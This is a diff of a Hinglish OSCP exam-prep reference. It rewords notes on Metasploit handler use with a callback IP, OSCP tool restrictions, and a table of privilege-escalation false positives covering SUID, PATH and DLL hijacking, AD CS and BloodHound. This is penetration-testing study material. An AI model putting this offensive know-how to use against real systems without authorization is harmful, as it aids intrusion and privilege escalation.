 # phir kaam ho jane par handler ki numeric job ID ke saath jobs -k use karo.
 </code></pre>
-<p><strong>Chalane se pehle check karo:</strong> <code>10.10.14.2</code> ko apne asal Kali callback IP se badlo, aur <code>PAYLOAD</code>, <code>LHOST</code> aur <code>LPORT</code> ko apne banaye ek payload se match karo. Linux shell example Meterpreter payload <em>nahi</em> hai. Windows ya staged payload ke liye, Linux wala aankh band karke copy karne ke bajaye asal matching handler payload chuno. <code>jobs</code> listeners list karta hai; <code>sessions</code> bane hue sessions list karta hai.</p>
-<p><strong>OSCP pabandi:</strong> official exam guide saaf taur par <code>exploit/multi/handler</code> aur <code>msfvenom</code> ko targets ke paar ijazat deta hai, <em>lekin Meterpreter aur Auxiliary/Exploit/Post modules ek chune hue target tak seemit hain</em>; Metasploit pivoting nahi. <code>ExitOnSession false</code> listener banaye rakhne ke liye hai, restricted payloads ko machines ke paar dobara use karne ki ijazat <strong>nahi</strong>. Dekho <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide" target="_blank" rel="noopener noreferrer">OffSec exam guide ↗</a> aur <a data-pre-exam-only href="https://github.com/rapid7/metasploit-framework/blob/master/documentation/cli/msfconsole/jobs.md" target="_blank" rel="noopener noreferrer">Rapid7 background jobs documentation ↗</a>.</p>
+<p><strong>Chalane se pehle check karo:</strong> <code>10.10.14.2</code> ko apne asal Kali callback IP se badlo, aur <code>PAYLOAD</code>, <code>LHOST</code> aur <code>LPORT</code> ko apne banaye hue payload se match karo. Linux shell example Meterpreter payload <em>nahi</em> hai. Windows ya staged payload ke liye, Linux wala example aankh band karke copy mat karo; matching handler payload chuno. <code>jobs</code> listeners list karta hai; <code>sessions</code> bane hue sessions list karta hai.</p>
+<p><strong>OSCP pabandi:</strong> official exam guide saaf taur par <code>exploit/multi/handler</code> aur <code>msfvenom</code> ko saari target machines par allow karta hai, <em>lekin Meterpreter aur Auxiliary/Exploit/Post modules sirf ek chune hue target par allowed hain</em>; Metasploit pivoting nahi. <code>ExitOnSession false</code> listener chalta rakhne ke liye hai — iska matlab ye nahi ki restricted payloads dusri machines par dobara use kar sakte ho, iski ijazat <strong>nahi</strong>. Dekho <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide" target="_blank" rel="noopener noreferrer">OffSec exam guide ↗</a> aur <a data-pre-exam-only href="https://github.com/rapid7/metasploit-framework/blob/master/documentation/cli/msfconsole/jobs.md" target="_blank" rel="noopener noreferrer">Rapid7 background jobs documentation ↗</a>.</p>
 <h3>Responder</h3>
-<p><strong>Responder tool khud allowed listed hai</strong>, lekin <strong>poisoning aur spoofing allowed nahi hain</strong>. Isliye <strong>sirf analyze mode</strong> use karo aur LLMNR/NBT-NS poisoning ya spoofing mat karo.</p>
-<h3>Allowed/open-book vyavhaar</h3>
+<p><strong>Responder tool allowed list me hai</strong>, lekin <strong>poisoning aur spoofing allowed nahi hai</strong>. Isliye <strong>sirf analyze mode</strong> use karo aur LLMNR/NBT-NS poisoning ya spoofing mat karo.</p>
+<h3>Allowed / open-book — kya chalega</h3>
 <ul>
-<li>Nmap/NSE, Nikto, Burp <strong>Free/Community</strong>, DirBuster aur aam manual tools allowed hain jab woh koi restricted action na karein.</li>
-<li>BloodHound Legacy/CE, SharpHound, PowerView, Rubeus, evil-winrm, Mimikatz, Impacket aur PrintSpoofer ko OffSec ne allowed examples ke taur par list kiya hai.</li>
-<li>Online notes/resources allowed hain, lekin exam help ke liye kisi dusre vyakti/community se <strong>mat</strong> poochho.</li>
-<li>PowerShell Core / PSSession interactive shell ke taur par maana jata hai.</li>
-<li>Exam-environment files, applications ya source locally download mat karo jab tak target compromise karne ke liye zaroori na ho; objective poora hone ke baad aisi koi bhi local copy delete kar do.</li>
-<li>Online guessing default enumeration step nahi hai: pehle scope, lockout/rate-limit risk aur jaane hue usernames check karo; evidence-based shortlist use karo aur jab signal behtar na ho to ruk jao.</li>
-<li>Har report target/IP ko saaf (unambiguous) rakho aur section order ko control panel se verify karo; OffSec kehta hai ki machines usi order me graded aur valued hoti hain jis order me document ki gayi hon.</li>
-<li>Final <code>.7z</code> Kali par banao, PDF ko aankhon se review karo, upload MD5 compare karo, aur final <strong>Submit File</strong> button click karo.</li>
-<li>Saari exam activity proctored host par hi honi chahiye.</li>
+<li>Nmap/NSE, Nikto, Burp <strong>Free/Community</strong>, DirBuster aur aam manual tools allowed hain, bas wo koi restricted action na karein.</li>
+<li>BloodHound Legacy/CE, SharpHound, PowerView, Rubeus, evil-winrm, Mimikatz, Impacket aur PrintSpoofer ko OffSec ne allowed examples me list kiya hai.</li>
+<li>Online notes/resources allowed hain, lekin exam help ke liye kisi aur insaan ya community se <strong>mat</strong> poochho.</li>
+<li>PowerShell Core / PSSession ko interactive shell maana jata hai.</li>
+<li>Exam-environment ki files, applications ya source apni machine par download mat karo, jab tak target compromise karne ke liye zaroori na ho. Objective poora ho jaye to aisi local copy delete kar do.</li>
+<li>Online guessing default enumeration step nahi hai: pehle scope, lockout/rate-limit risk aur pata chale hue usernames check karo. Evidence-based shortlist use karo, aur signal behtar na ho to ruk jao.</li>
+<li>Report me har target/IP saaf-saaf likho aur section order control panel se verify karo. OffSec kehta hai ki machines usi order me grade hoti hain jis order me tumne unhe document kiya hai.</li>
+<li>Final <code>.7z</code> Kali par banao, PDF ko khud khol kar review karo, upload MD5 compare karo, aur final <strong>Submit File</strong> button click karo.</li>
+<li>Saari exam activity proctored host par hi karo.</li>
 <li>Exam wale din official guide hamesha dobara check karo kyunki tool rules badal sakte hain.</li>
 </ul>
-<p>Official references (aadhikarik sandarbh):</p>
+<p>Official references:</p>
 <ul>
 <li><a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide" target="_blank" rel="noopener noreferrer">https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide ↗</a></li>
 <li><a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/4412170923924-OSCP-Exam-FAQ" target="_blank" rel="noopener noreferrer">https://help.offsec.com/hc/en-us/articles/4412170923924-OSCP-Exam-FAQ ↗</a></li>
@@ -321,7 +321,7 @@ sessions -i 1
 <p><strong>Rules ki aakhiri jaanch:</strong> 24 Sep 2026.<br/>
 Agar rules badlein to official OffSec Exam Guide/FAQ hamesha is checklist se upar rehte hain.</p>
 </blockquote>
-<h3>Label legend (labelon ka matlab)</h3>
+<h3>Labels ka matlab</h3>
 <pre class="ref-code"><code class="language-text">✅ EXAM-COMPATIBLE — exam ke hisaab se theek
    Ye action abhi published OSCP+ rules ke hisaab se theek hai.
    Ye ACTION ke baare me hai, kisi tool ke har feature ki khuli ijazat nahi.
@@ -342,7 +342,7 @@ Agar rules badlein to official OffSec Exam Guide/FAQ hamesha is checklist se upa
 ! LAST RESORT — aakhiri upaay
    Zyada risk wala, nazuk, bigaadne wala, ya kam bharose wala, jab tak exact prerequisites match na karein.
 </code></pre>
-<h3>Prerequisite markers (zaroori sharton ke nishan)</h3>
+<h3>Prerequisite markers (pehle chahiye wali shartein)</h3>
 <pre class="ref-code"><code class="language-text">[REQ:LOCAL_SHELL]       local command execution pehle se mil chuka hai
 [REQ:DOMAIN_CREDS]      sahi AD credentials
 [REQ:WRITE_ACCESS]      exact target file/dir/object writable hai
@@ -354,7 +354,7 @@ Agar rules badlein to official OffSec Exam Guide/FAQ hamesha is checklist se upa
 [REQ:CONFIG]            vulnerable configuration pakki hai, andaza nahi
 [REQ:SAFE_RECOVERY]     failure/crash se exam ka raasta khoye bina wapas aa sakte ho
 </code></pre>
-<h3>Sabse mahatvapurna exam-rule antar</h3>
+<h3>Exam rules me sabse bada farq</h3>
 <pre class="ref-code"><code class="language-text">TOOL KA NAAM ≠ APNE AAP ALLOWED YA MANA
 
 Poochho:
@@ -367,7 +367,7 @@ Responder poisoning/spoofing saaf taur par allowed NAHI hai.
 BloodHound / SharpHound / Impacket / PrintSpoofer are listed as allowed examples.
 Mana kiya gaya feature ya action mana hi rehta hai, chahe allowed tool se chalaya jaye.
 </code></pre>
-<h3>Current rules jinhe ye file sakht pabandiyan maanti hai</h3>
+<h3>Current rules jinhe ye file sakht pabandi maanti hai</h3>
 <pre class="ref-code"><code class="language-text">❌ Active exam ke dauraan AI/LLM chatbot ka use
 ❌ Reporting phase ke dauraan AI/LLM chatbot ka use
 ❌ SQLmap / SQLninja / isi tarah ka automatic exploitation
@@ -396,7 +396,7 @@ Mana kiya gaya feature ya action mana hi rehta hai, chahe allowed tool se chalay
 [ ] Submit local.txt/proof.txt to control panel BEFORE exam ends
 [ ] Report se har attack step dobara ho sakna chahiye
 </code></pre>
-<h3>2026 tool snapshot (toolon ki haal ki sthiti)</h3>
+<h3>2026 tool snapshot (tools ki abhi ki sthiti)</h3>
 <pre class="ref-code"><code class="language-text">NetExec / nxc
   Kali package dekha gaya: 1.5.1
   Abhi ke binaries: netexec, nxc, nxcdb
@@ -443,7 +443,7 @@ rusthound-ce -h 2&gt;/dev/null | head
 <p>Agar syntax alag ho:</p>
 <pre class="ref-code"><code class="language-text">RUKO → local --help padho → syntax theek karo → apni personal copy update karo.
 </code></pre>
-<p>Primary/current references (mukhya/current sandarbh):</p>
+<p>Primary/current references:</p>
 <ul>
 <li><a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide" target="_blank" rel="noopener noreferrer">https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide ↗</a></li>
 <li><a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/4412170923924-OSCP-Exam-FAQ" target="_blank" rel="noopener noreferrer">https://help.offsec.com/hc/en-us/articles/4412170923924-OSCP-Exam-FAQ ↗</a></li>
@@ -456,16 +456,16 @@ rusthound-ce -h 2&gt;/dev/null | head
 </ul>
 </details>
 <details id="ref-v5-false-positive-rabbit-hole-database">
-<summary>🕳️ FALSE-POSITIVE / RABBIT-HOLE DATABASE (GALAT-ALARM / BHATAKNE WALE RAASTON KA DATABASE)</summary>
+<summary>🕳️ FALSE-POSITIVE / RABBIT-HOLE DATABASE (GALAT ALARM / TIME BARBAAD KARNE WALE RAASTE)</summary>
 <p><code>[FALSE-POSITIVE] [V5:FALSE-POSITIVE] [STUCK:VALIDATE]</code> <em>(V5 tag purane bookmarks/searches ke liye rakha gaya hai)</em></p>
-<p><strong>Priority key — table me poora likha hai, sirf symbol nahi:</strong> <strong>! Validate hone tak peecha mat karo</strong> — finding ummeed-jagati lagti hai lekin ye jaana-pehchana false-positive jaal hai, isliye pehle har prerequisite validate karo; <strong>△ Sharton par</strong> — sirf tab jaanch karo jab listed prerequisites sahi niklein; <strong>✓ Jaanch ke layak</strong> — listed checks pass hote hi finding asal candidate hai.</p>
+<p><strong>Priority key — table me poora matlab likha hai, sirf symbol nahi:</strong> <strong>! Validate hone tak peecha mat karo</strong> — finding promising lagti hai, lekin ye jaana-pehchana false-positive trap hai — pehle har prerequisite validate karo; <strong>△ Sharton par</strong> — sirf tab check karo jab listed prerequisites sach me pure hon; <strong>✓ Jaanch ke layak</strong> — listed checks pass ho jayein to finding asal candidate hai.</p>
 <table class="ref-table">
 <thead>
 <tr>
 <th>Finding (jo mila)</th>
-<th>Aam galat nishkarsh</th>
-<th>Peecha karne se pehle validate karo</th>
-<th>Priority (prathmikta)</th>
+<th>Aam galatfehmi</th>
+<th>Peeche padne se pehle validate karo</th>
+<th>Priority</th>
 </tr>
 </thead>
 <tbody>
@@ -485,49 +485,49 @@ rusthound-ce -h 2&gt;/dev/null | head
 <td>Standard SUID binary</td>
 <td>“GTFOBins = root”</td>
 <td>exact binary, SUID bit, allowed args, privilege-dropping behavior</td>
-<td>△ Sharton par — sirf tab jaanch karo jab listed prerequisites sahi niklein</td>
+<td>△ Sharton par — sirf tab check karo jab listed prerequisites sach me pure hon</td>
 </tr>
 <tr>
 <td>Custom SUID binary</td>
 <td>“anjaan = exploitable”</td>
-<td><code>strings</code>, <code>ldd</code>, binary ka non-setuid wrapper chalao / <code>LD_TRACE_LOADED_OBJECTS</code> sirf tab check karo jab safe ho (strace/ltrace privileges gira dete hain ya setuid binary par mana ho jate hain), file/config/library/PATH dependencies</td>
+<td><code>strings</code>, <code>ldd</code>, binary ka non-setuid wrapper chalao / <code>LD_TRACE_LOADED_OBJECTS</code> sirf tab check karo jab safe ho (strace/ltrace privileges drop kar dete hain, ya setuid binary par chalne se rok diye jate hain), file/config/library/PATH dependencies</td>
 <td>✓ Jaanch ke layak</td>
 </tr>
 <tr>
 <td>Writable PATH directory</td>
 <td>“PATH hijack kaam karega”</td>
-<td>privileged process attacker-controlled PATH use karta hai <strong>aur</strong> relative executable bulata hai</td>
-<td>△ Sharton par — sirf tab jaanch karo jab listed prerequisites sahi niklein</td>
+<td>privileged process attacker-controlled PATH use karta hai <strong>aur</strong> executable ko relative path se chalata hai</td>
+<td>△ Sharton par — sirf tab check karo jab listed prerequisites sach me pure hon</td>
 </tr>
 <tr>
 <td>Writable library directory</td>
 <td>“.so daala = root”</td>
-<td>privileged process asal me wahi library/path load karta hai; architecture/naam match</td>
-<td>△ Sharton par — sirf tab jaanch karo jab listed prerequisites sahi niklein</td>
+<td>privileged process asal me wahi library/path load karta hai; architecture aur naam bhi match hona chahiye</td>
+<td>△ Sharton par — sirf tab check karo jab listed prerequisites sach me pure hon</td>
 </tr>
 <tr>
 <td>Root cron/systemd unit maujood hai</td>
 <td>“scheduled privesc”</td>
-<td>execute hone wala target/config/parent asal me writable; trigger/samaya pata hai</td>
+<td>jo target/config/parent execute hoga, wo asal me writable hai; trigger aur samay pata hai</td>
 <td>✓ Agar writable ho to jaanch ke layak</td>
 </tr>
 <tr>
 <td>Docker installed hai</td>
 <td>“Docker = root”</td>
 <td>group membership/socket access/privileged container/host mounts</td>
-<td>△ Sharton par — sirf tab jaanch karo jab listed prerequisites sahi niklein</td>
+<td>△ Sharton par — sirf tab check karo jab listed prerequisites sach me pure hon</td>
 </tr>
 <tr>
 <td>NFS export maujood hai</td>
 <td>“NFS = root”</td>
 <td>write access + trust model + <code>no_root_squash</code>/UID behavior</td>
-<td>△ Sharton par — sirf tab jaanch karo jab listed prerequisites sahi niklein</td>
+<td>△ Sharton par — sirf tab check karo jab listed prerequisites sach me pure hon</td>
 </tr>
 <tr>
 <td>Unquoted Windows service path</td>
 <td>“turant SYSTEM”</td>
-<td>privileged service + candidate path writable + restart/trigger sambhav</td>
-<td>△ Sharton par — sirf tab jaanch karo jab listed prerequisites sahi niklein</td>
+<td>privileged service + candidate path writable + restart/trigger mumkin hai</td>
+<td>△ Sharton par — sirf tab check karo jab listed prerequisites sach me pure hon</td>
 </tr>
 <tr>
 <td>Writable Windows service binary</td>
@@ -551,60 +551,60 @@ rusthound-ce -h 2&gt;/dev/null | head
 <td>Procmon me dikhi missing DLL</td>
 <td>“DLL hijack kaam karega”</td>
 <td>privileged process + search order + writable load location + architecture</td>
-<td>△ Sharton par — sirf tab jaanch karo jab listed prerequisites sahi niklein</td>
+<td>△ Sharton par — sirf tab check karo jab listed prerequisites sach me pure hon</td>
 </tr>
 <tr>
 <td>LAPS deployed hai</td>
 <td>“Main admin password padh sakta hoon”</td>
-<td>current principal ke paas sambandhit attribute par asal read permission hai</td>
-<td>△ Sharton par — sirf tab jaanch karo jab listed prerequisites sahi niklein</td>
+<td>current principal ke paas us attribute par asal me read permission hai</td>
+<td>△ Sharton par — sirf tab check karo jab listed prerequisites sach me pure hon</td>
 </tr>
 <tr>
 <td>AD CS installed hai</td>
 <td>“ESC raasta hai”</td>
 <td>vulnerable template/CA config + enrollment/control rights + auth EKU/mapping</td>
-<td>△ Sharton par — sirf tab jaanch karo jab listed prerequisites sahi niklein</td>
+<td>△ Sharton par — sirf tab check karo jab listed prerequisites sach me pure hon</td>
 </tr>
 <tr>
 <td>BloodHound path maujood hai</td>
 <td>“ek click me DA”</td>
-<td>har edge ki exact permission, object, prerequisite aur reachable host</td>
+<td>har edge ki exact permission, object aur prerequisite check karo, aur host reachable hai ya nahi</td>
 <td>✓ Jaanch ke layak — pehle validate karo</td>
 </tr>
 <tr>
 <td>SMB authentication safal hota hai</td>
 <td>“remote admin”</td>
-<td>share rights/admin status/remote execution authorization alag-alag</td>
-<td>△ Sharton par — sirf tab jaanch karo jab listed prerequisites sahi niklein</td>
+<td>share rights, admin status aur remote execution authorization — teeno alag cheezein hain</td>
+<td>△ Sharton par — sirf tab check karo jab listed prerequisites sach me pure hon</td>
 </tr>
 <tr>
 <td>NetExec failure batata hai</td>
 <td>“credentials kharab hain”</td>
-<td>exact protocol ko native/Impacket fallback se dobara try karo; domain format aur policy dekho</td>
-<td>△ Sharton par — sirf tab jaanch karo jab listed prerequisites sahi niklein</td>
+<td>usi protocol ko native/Impacket fallback se dobara try karo; domain format aur policy bhi dekho</td>
+<td>△ Sharton par — sirf tab check karo jab listed prerequisites sach me pure hon</td>
 </tr>
 <tr>
 <td>SMB chalta hai, WinRM fail hota hai</td>
 <td>“password galat hai”</td>
 <td>5985/5986 reachability + Remote Management Users/admin authorization + auth policy</td>
-<td>△ Sharton par — sirf tab jaanch karo jab listed prerequisites sahi niklein</td>
+<td>△ Sharton par — sirf tab check karo jab listed prerequisites sach me pure hon</td>
 </tr>
 <tr>
-<td>MSSQL automation ajeeb result deta hai</td>
+<td>MSSQL automation ajeeb result de raha hai</td>
 <td>“SQL service bekaar hai”</td>
-<td><code>impacket-mssqlclient</code> aur exact domain/login case/context se manually verify karo</td>
-<td>△ Sharton par — sirf tab jaanch karo jab listed prerequisites sahi niklein</td>
+<td><code>impacket-mssqlclient</code> aur exact domain/login, case aur context ke saath manually verify karo</td>
+<td>△ Sharton par — sirf tab check karo jab listed prerequisites sach me pure hon</td>
 </tr>
 <tr>
 <td>403 response <code>[ERROR:403]</code></td>
 <td>“endpoint mar gaya hai”</td>
-<td>sahi vhost, auth context, path/method/normalization/backend antar</td>
-<td>△ Sharton par — sirf tab jaanch karo jab listed prerequisites sahi niklein</td>
+<td>sahi vhost, auth context, path/method, normalization aur backend ka farq dekho</td>
+<td>△ Sharton par — sirf tab check karo jab listed prerequisites sach me pure hon</td>
 </tr>
 <tr>
 <td>Internal listener</td>
 <td>“wahan pahunch nahi sakte”</td>
-<td>local access, route, pivot aur DNS us taraf se jahan se connection shuru hota hai</td>
+<td>local access, route, pivot aur DNS — usi side se jahan se connection shuru hoga</td>
 <td>✓ Jaanch ke layak</td>
 </tr>
 <tr>
@@ -616,7 +616,7 @@ rusthound-ce -h 2&gt;/dev/null | head
 <tr>
 <td>Snap confinement CVE</td>
 <td>“sandbox bypass = host root”</td>
-<td>sandbox escape/boundary asar ko seedhe host-root LPE se alag samjho</td>
+<td>sandbox escape/boundary wale asar ko seedha host-root LPE mat samjho</td>
 <td>! / △ Validate hone tak peecha mat karo; sharton par sirf tab jab checks pass hon</td>
 </tr>
 </tbody>
@@ -628,10 +628,10 @@ rusthound-ce -h 2&gt;/dev/null | head
 4. Kya main privileged behavior trigger kar sakta hoon?
 5. Kaunsa output safalta prove karta hai ya hypothesis ko galat saabit karta hai?
 </code></pre>
-<p>Agar tum <strong>5 me se 3</strong> ka jawab nahi de sakte, to exploit karne se pehle aur enumerate karo.</p>
+<p>Agar tum <strong>5 me se 3</strong> ka jawab nahi de sakte, to exploit se pehle aur enumeration karo.</p>
 </details>
 <details id="ref-table-of-contents">
-<summary>📋 TABLE OF CONTENTS (VISHAY-SOOCHI)</summary>
+<summary>📋 TABLE OF CONTENTS</summary>
 <pre class="ref-code"><code>00.  Preface — ye pehle padho (ye file)
 01.  Exam Cockpit — Layer 1, pehli parat (01-cockpit.html)
 02.  Enumeration — host discovery, Nmap, har service (02-enumeration.html)
@@ -653,8 +653,8 @@ rusthound-ce -h 2&gt;/dev/null | head
 <h1>🛫 OSCP EXAM COCKPIT</h1>
 <blockquote>
 <p><strong>Layer 1: pehle ye use karo.</strong><br/>
-Ye section full reference ke muqable jaan-boojhkar chhota hai.<br/>
-Isse tay karo ki <strong>aage kya karna hai</strong>, phir sirf zaroorat padne par tagged deep-reference section par jump karo.</p>
-<p><strong>Search convention:</strong> <code>Ctrl+F</code> se aisa tag dhoondho jaise <code>[PORT:445]</code>, <code>[LINUX:SUID]</code>, <code>[WIN:SEIMPERSONATE]</code>, <code>[AD:KERBEROS]</code>, ya <code>[ERROR:KRB_SKEW]</code>.</p>
+Ye section full reference se jaan-boojh kar chhota rakha gaya hai.<br/>
+Isse decide karo ki <strong>aage kya karna hai</strong>, phir zaroorat pade tabhi tagged deep-reference section par jump karo.</p>
+<p><strong>Search convention:</strong> <code>Ctrl+F</code> se tag dhoondho, jaise <code>[PORT:445]</code>, <code>[LINUX:SUID]</code>, <code>[WIN:SEIMPERSONATE]</code>, <code>[AD:KERBEROS]</code>, ya <code>[ERROR:KRB_SKEW]</code>.</p>
 </blockquote>
 <hr/>
